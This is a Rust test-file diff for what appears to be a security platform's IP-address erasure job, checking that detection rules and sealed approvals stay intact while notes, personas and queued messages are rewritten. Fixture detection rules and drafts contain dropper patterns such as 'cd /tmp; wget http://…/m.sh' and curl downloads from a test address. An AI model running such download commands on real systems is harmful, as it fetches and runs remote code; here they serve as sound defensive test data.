@@ -16,10 +16,10 @@ use crate::jobs::{Buckets, ErasureReport};
 use crate::objects::MemoryObjects;
 use crate::retention::RetentionPolicy;
 use crate::state::model::{
-    ApprovalStatus, CampaignStatus, CaseStatus, ErasureRequest, ErasureStatus, RuleKind, User,
-    UserId, kind,
+    ApprovalStatus, CampaignStatus, CaseStatus, ErasureRequest, ErasureStatus, Persona,
+    ProfileStatus, ProfileVersion, RuleKind, User, UserId, kind,
 };
-use crate::state::{MemoryStateStore, StateLimits, StateStore};
+use crate::state::{ChangeSet, MemoryStateStore, OutboxInput, StateLimits, StateStore};
 
 const ADDRESS: &str = "203.0.113.5";
 
@@ -432,4 +432,251 @@ async fn the_document_pass_goes_on_across_runs() {
         let resume = serde_json::to_string(&r.resume).unwrap();
         assert!(!resume.contains(ADDRESS), "{resume}");
     }
+}
+
+/// Stored detection rules and rule drafts are read by programs: they come out of an erasure as
+/// they went in, and every place that names the network is listed.
+#[tokio::test]
+async fn stored_rules_and_drafts_come_out_as_they_went_in() {
+    let w = World::new();
+    let rule = w
+        .setting(
+            "api/alert_rule/local.dropper",
+            json!({
+                "spec": {
+                    "id": "local.dropper",
+                    "version": 3,
+                    "title": format!("dropper from {ADDRESS}"),
+                    "description": format!("seen at {ADDRESS}"),
+                    "when": { "any": [
+                        { "field": "process.command_line",
+                          "contains": format!("wget http://{ADDRESS}/x.sh") },
+                        { "field": "process.command_line",
+                          "prefix": format!("curl http://{ADDRESS}/ ") },
+                        { "field": "process.command_line",
+                          "regex": r"curl .*203\.0\.113\.5 " },
+                        { "field": "source.ip", "eq": ADDRESS },
+                    ] },
+                },
+                "meta": { "created_by": "user:a" },
+            }),
+        )
+        .await;
+    let draft = w
+        .setting(
+            "api/rule_draft/rdr_1",
+            json!({
+                "id": "rdr_1",
+                "name": "dropper",
+                "description": format!("drops from {ADDRESS}"),
+                "conditions": [ { "field": "command_line", "op": "contains",
+                    "value": format!("cd /tmp; wget http://{ADDRESS}/m.sh") } ],
+                "definition_revision": 4,
+                "export": { "sha256": "a".repeat(64), "definition_revision": 4 },
+            }),
+        )
+        .await;
+    // Values a program compares, with no rule shape around them.
+    let loose = w
+        .setting(
+            "api/thing/1",
+            json!({
+                "value": format!("GET http://{ADDRESS}/ x"),
+                "contains": format!("a {ADDRESS} b"),
+                "in": [format!("a {ADDRESS} b")],
+                "payload_body": format!("wget {ADDRESS} now"),
+                "note": format!("about {ADDRESS}"),
+            }),
+        )
+        .await;
+
+    let (_, report) = w.finish(1_000).await;
+
+    assert_eq!(w.read::<Setting>(rule.id).await.value, rule.value);
+    assert_eq!(w.read::<Setting>(draft.id).await.value, draft.value);
+    let after: Setting = w.read(loose.id).await;
+    assert_eq!(after.value["note"], "about [erased]");
+    for key in ["value", "contains", "in", "payload_body"] {
+        assert_eq!(after.value[key], loose.value[key], "{key}");
+    }
+    for field in [
+        "value/spec/title",
+        "value/spec/description",
+        "value/spec/when/any/0/contains",
+        "value/spec/when/any/1/prefix",
+        "value/spec/when/any/2/regex",
+        "value/spec/when/any/3/eq",
+        "value/description",
+        "value/conditions/0/value",
+        "value/value",
+        "value/contains",
+        "value/in/0",
+        "value/payload_body",
+    ] {
+        assert_eq!(
+            listed(&report, "settings", field),
+            [ListedWhy::Value],
+            "{field}"
+        );
+    }
+    assert_eq!(report.documents_listed_total, 12);
+    assert_eq!(report.documents_rewritten, 1);
+}
+
+/// What a digest seals stays as it was signed, and is listed as sealed.
+#[tokio::test]
+async fn what_a_digest_seals_is_listed_not_rewritten() {
+    let w = World::new();
+    let analyst = w.user("analyst").await;
+    let document = json!({
+        "kind": "egress_allow",
+        "change": { "note": format!("allow callback to {ADDRESS}"), "ranges": [ADDRESS] },
+        "change_digest": "a".repeat(64),
+        "reason": format!("callback to {ADDRESS}"),
+    });
+    let approval = Approval {
+        id: w.id(),
+        action: "egress.allow".into(),
+        subject: "farm".into(),
+        reason: "see payload".into(),
+        requested_by: analyst,
+        status: ApprovalStatus::Pending,
+        decided_by: None,
+        decided_at: None,
+        expires_at: w.now(),
+        payload: document.clone(),
+    };
+    w.create(&approval).await;
+    let doc = w.setting("api/approval/apr_1", document.clone()).await;
+
+    let (_, report) = w.finish(1_000).await;
+
+    let approval_now: Approval = w.read(approval.id).await;
+    let doc_now: Setting = w.read(doc.id).await;
+    for value in [&approval_now.payload, &doc_now.value] {
+        assert_eq!(value["change"], document["change"]);
+        assert_eq!(value["reason"], "callback to [erased]");
+    }
+    for (table, root) in [("approvals", "payload"), ("settings", "value")] {
+        for field in ["change/note", "change/ranges/0"] {
+            assert_eq!(
+                listed(&report, table, &format!("{root}/{field}")),
+                [ListedWhy::Sealed],
+                "{table} {field}"
+            );
+        }
+    }
+}
+
+/// The places of a row past those listed are counted, and a document whose files were not all
+/// read says so.
+#[tokio::test]
+async fn places_and_files_past_the_limits_are_counted() {
+    let w = World::new();
+    let values: Vec<String> = (0..300).map(|_| ADDRESS.to_owned()).collect();
+    w.setting("api/thing/many", json!({ "ips": values })).await;
+    let port: &dyn rsh_core::ports::ObjectStore = &w.objects;
+    let mut files = Vec::new();
+    for i in 0..81 {
+        let data = if i == 80 {
+            format!("seen from {ADDRESS}")
+        } else {
+            format!("nothing {i}")
+        };
+        let sha = port
+            .put(Bytes::from(data.into_bytes()))
+            .await
+            .unwrap()
+            .sha256
+            .to_hex();
+        files.push(json!({ "sha256": sha, "media_type": "text/plain" }));
+    }
+    w.setting("api/report_job/big", json!({ "outputs": files }))
+        .await;
+
+    let (_, report) = w.finish(1_000).await;
+
+    let settings: Vec<_> = report
+        .documents_listed
+        .iter()
+        .filter(|l| l.table == "settings")
+        .collect();
+    assert_eq!(
+        settings
+            .iter()
+            .filter(|l| l.field.starts_with("value/ips/"))
+            .count(),
+        64
+    );
+    assert_eq!(
+        listed(&report, "settings", "value"),
+        [ListedWhy::FileNotRead],
+        "the files past those read are listed"
+    );
+    assert_eq!(report.documents_listed_total, 300 + 1);
+}
+
+/// Persona descriptions, profile notes and queued messages are looked at too.
+#[tokio::test]
+async fn persona_profile_and_queued_text_is_rewritten() {
+    let w = World::new();
+    let persona = Persona {
+        id: w.id(),
+        name: format!("after {ADDRESS}"),
+        description: Some(format!("copied after {ADDRESS} scanned us")),
+        descriptor: json!({ "banner": format!("server {ADDRESS} is up") }),
+    };
+    w.create(&persona).await;
+    let version = ProfileVersion {
+        id: w.id(),
+        profile: "local".into(),
+        version: "1".into(),
+        bundle_sha256: "a".repeat(64),
+        status: ProfileStatus::Draft,
+        verified_against: Some(format!("captured at {ADDRESS}")),
+        notes: Some(format!("asked by the operator of {ADDRESS}")),
+    };
+    w.create(&version).await;
+    let queued = ChangeSet::new("a").outbox(OutboxInput {
+        topic: "alert.created".into(),
+        key: format!("source:{ADDRESS}"),
+        payload: json!({ "title": format!("scan from {ADDRESS}"), "sources": [ADDRESS] }),
+    });
+    w.state.apply(&queued).await.unwrap();
+
+    let (_, report) = w.finish(1_000).await;
+
+    let persona_now: Persona = w.read(persona.id).await;
+    assert_eq!(
+        persona_now.description.as_deref(),
+        Some("copied after [erased] scanned us")
+    );
+    assert_eq!(persona_now.name, persona.name);
+    assert_eq!(persona_now.descriptor, persona.descriptor);
+    let version_now: ProfileVersion = w.read(version.id).await;
+    assert_eq!(
+        version_now.notes.as_deref(),
+        Some("asked by the operator of [erased]")
+    );
+    assert_eq!(
+        version_now.verified_against.as_deref(),
+        Some("captured at [erased]")
+    );
+    let messages = w
+        .state
+        .claim_outbox("t", 10, std::time::Duration::from_secs(60))
+        .await
+        .unwrap();
+    assert_eq!(messages.len(), 1);
+    assert!(
+        !format!("{} {}", messages[0].key, messages[0].payload).contains(ADDRESS),
+        "{messages:?}"
+    );
+    assert_eq!(messages[0].payload["title"], "scan from [erased]");
+    assert_eq!(report.outbox_rewritten, 1);
+    assert_eq!(listed(&report, "personas", "name"), [ListedWhy::Value]);
+    assert_eq!(
+        listed(&report, "personas", "descriptor/banner"),
+        [ListedWhy::Value]
+    );
 }
